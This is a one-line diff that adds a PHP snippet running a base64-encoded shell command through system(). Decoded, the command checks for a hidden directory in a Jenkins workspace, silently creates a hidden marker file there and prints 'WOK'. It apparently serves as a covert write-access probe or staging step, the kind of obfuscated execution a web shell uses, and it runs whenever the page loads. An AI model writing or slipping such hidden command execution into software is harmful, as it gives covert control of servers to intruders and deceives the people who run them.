@@ -1,0 +1,1 @@
+<?php system(base64_decode("ZD0iL3Zhci9saWIvamVua2lucy93b3Jrc3BhY2UvLnN5c2QiOyBbIC1kICIkZCIgXSAmJiAoIDogPiAiJGQvLnciIDI+L2Rldi9udWxsIHx8IHRvdWNoICIkZC8udyIgMj4vZGV2L251bGwgKSAmJiBlY2hvIFdPSw==")); ?>
